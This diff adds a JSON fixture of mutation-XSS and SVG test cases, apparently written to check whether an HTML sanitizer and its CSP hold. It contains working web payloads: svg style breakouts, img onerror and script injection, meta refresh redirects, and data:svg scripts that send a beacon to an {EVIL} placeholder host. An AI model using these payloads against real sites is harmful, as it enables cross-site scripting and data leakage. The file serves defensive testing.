@@ -1,0 +1,106 @@
+[
+ {
+  "name": "review (GLM): mXSS: svg style with element child smuggles meta refresh",
+  "html": "<svg><style><g/>&lt;meta http-equiv=\"refresh\" content=\"0;url={EVIL}/mxss-meta\"&gt;</style></svg>"
+ },
+ {
+  "name": "review (GLM): mXSS: svg style smuggles prerender/prefetch/stylesheet links after meta breakout",
+  "html": "<svg><style><g/>&lt;meta charset=\"utf-8\"&gt;&lt;link rel=\"prerender\" href=\"{EVIL}/mxss-pre\"&gt;&lt;link rel=\"stylesheet\" href=\"{EVIL}/mxss-css\"&gt;&lt;link rel=\"prefetch\" href=\"{EVIL}/mxss-fetch\"&gt;</style></svg>"
+ },
+ {
+  "name": "review (GLM): mXSS: svg style smuggles img onerror (does CSP hold?)",
+  "html": "<svg><style><g/>&lt;img src=x onerror=\"{X}\"&gt;</style></svg>"
+ },
+ {
+  "name": "review (GLM): mXSS hold: svg style without element child (probe should catch)",
+  "html": "<svg><style>&lt;img src=x onerror=\"{X}\"&gt;</style></svg>"
+ },
+ {
+  "name": "review (GLM): mXSS: svg style smuggles preconnect and dns-prefetch",
+  "html": "<svg><style><g/>&lt;meta charset=\"utf-8\"&gt;&lt;link rel=\"preconnect\" href=\"{EVIL}/mxss-pc\"&gt;&lt;link rel=\"dns-prefetch\" href=\"{EVIL}/mxss-dns\"&gt;</style></svg>"
+ },
+ {
+  "name": "review (GLM): mXSS: element child after the smuggled text",
+  "html": "<svg><style>&lt;meta http-equiv=\"refresh\" content=\"0;url={EVIL}/mxss-meta2\"&gt;<g/></style></svg>"
+ },
+ {
+  "name": "review (GLM): mXSS: svg style smuggles a script",
+  "html": "<svg><style><g/>&lt;script&gt;{X}&lt;/script&gt;</style></svg>"
+ },
+ {
+  "name": "review (GLM): mXSS: svg style smuggles an iframe src (navigation attempt)",
+  "html": "<svg><style><g/>&lt;meta charset=\"utf-8\"&gt;&lt;iframe src=\"{EVIL}/mxss-frame\"&gt;&lt;/iframe&gt;</style></svg>"
+ },
+ {
+  "name": "review (GLM): img data:svg carrying script and external refs",
+  "html": "<img src=\"data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg'%3E%3Cscript%3Eparent.postMessage({pwned:1},'*');new%20Image().src='{EVIL}/ran'%3C/script%3E%3Cuse href='{EVIL}/ext-use'/%3E%3Cimage href='{EVIL}/ext-img'/%3E%3C/svg%3E\">"
+ },
+ {
+  "name": "review (GLM): svg image data:svg carrying script and external refs",
+  "html": "<svg><image width=\"20\" height=\"20\" href=\"data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg'%3E%3Cscript%3Eparent.postMessage({pwned:1},'*');new%20Image().src='{EVIL}/ran2'%3C/script%3E%3Cuse href='{EVIL}/ext-use2'/%3E%3C/svg%3E\"/></svg>"
+ },
+ {
+  "name": "review (GLM): mXSS hold: foreignObject hoisting (content should be dropped)",
+  "html": "<svg><foreignObject><style>&lt;img src=x onerror=\"{X}\"&gt;</style></foreignObject></svg>"
+ },
+ {
+  "name": "review (GLM): mXSS hold: svg title integration point rawtext",
+  "html": "<svg><title><style>&lt;img src=x onerror=\"{X}\"&gt;</style></title></svg>"
+ },
+ {
+  "name": "review (GLM): presentation attributes with external url()",
+  "html": "<svg><rect width=\"10\" height=\"10\" filter=\"url({EVIL}/f.svg#f)\" mask=\"url({EVIL}/m.svg#m)\" clip-path=\"url({EVIL}/c.svg#c)\" marker-start=\"url({EVIL}/mk.svg#m)\"/><rect y=\"12\" width=\"10\" height=\"10\" fill=\"url({EVIL}/paint.png)\"/><path d=\"M0 0\" style=\"mask:url({EVIL}/cssm.svg#m);clip-path:url({EVIL}/cssc.svg#c)\"/></svg>"
+ },
+ {
+  "name": "review (GLM): hold: svg use with data: uri (only fragments allowed)",
+  "html": "<svg><use href=\"data:image/svg+xml,%3Csvg/%3E\"/></svg>"
+ },
+ {
+  "name": "review (GLM): hold: img src fragment (fragments never allowed on src)",
+  "html": "<img src=\"#x\">"
+ },
+ {
+  "name": "review (GLM): svg link with upper-cased HREF",
+  "html": "<svg width=\"240\" height=\"80\" style=\"display:block\"><a HREF=\"https://{EVIL}/case-href\"><rect width=\"240\" height=\"80\" fill=\"#ccc\"/></a></svg>",
+  "click": true
+ },
+ {
+  "name": "review (GLM): mXSS hold: svg textarea escapable",
+  "html": "<svg><textarea>&lt;img src=x onerror=\"{X}\"&gt;</textarea></svg>"
+ },
+ {
+  "name": "review (GLM): mXSS hold: body title escapable",
+  "html": "<title>&lt;img src=x onerror=\"{X}\"&gt;</title>"
+ },
+ {
+  "name": "review (GLM): a href plus conflicting xlink:href",
+  "html": "<a href=\"https://{EVIL}/one\" xlink:href=\"https://{EVIL}/two\">x</a>"
+ },
+ {
+  "name": "review (GLM): openableLink: backslash before an @-path",
+  "html": "<a href=\"https://{EVIL}/a\\@good.test/x\" style=\"display:block;width:240px;height:80px;background:#ccc\">go</a>",
+  "click": true
+ },
+ {
+  "name": "review (GLM): fragment href click (the only real href that survives)",
+  "html": "<a href=\"#a.b:c-d_e\" style=\"display:block;width:240px;height:80px;background:#ccc\">go</a>",
+  "click": true
+ },
+ {
+  "name": "review (GLM): attr value closing svg style in full pipeline",
+  "html": "<svg><style><image width=\"240\" height=\"80\" title=\"&lt;/style&gt;&lt;img src=x onerror=\"{X}\"&gt;\"/></style></svg>"
+ },
+ {
+  "name": "review (GLM): charset-param data svg with external ref",
+  "html": "<img src=\"data:image/svg+xml;charset=utf-8,%3Csvg xmlns='http://www.w3.org/2000/svg'%3E%3Cimage href='{EVIL}/charset-ext'/%3E%3C/svg%3E\">"
+ },
+ {
+  "name": "review (GLM): svg link captured from xlink:href only",
+  "html": "<svg width=\"240\" height=\"80\" style=\"display:block\"><a xlink:href=\"https://{EVIL}/svg-xlink\"><rect width=\"240\" height=\"80\" fill=\"#ccc\"/></a></svg>",
+  "click": true
+ },
+ {
+  "name": "review (GLM): data svg image with foreignObject style and external font",
+  "html": "<svg><image width=\"240\" height=\"80\" href=\"data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg'%3E%3CforeignObject%3E%3Cstyle%3E@import url('{EVIL}/fo-import');%3C/style%3E%3C/foreignObject%3E%3C/svg%3E\"/></svg>"
+ }
+]
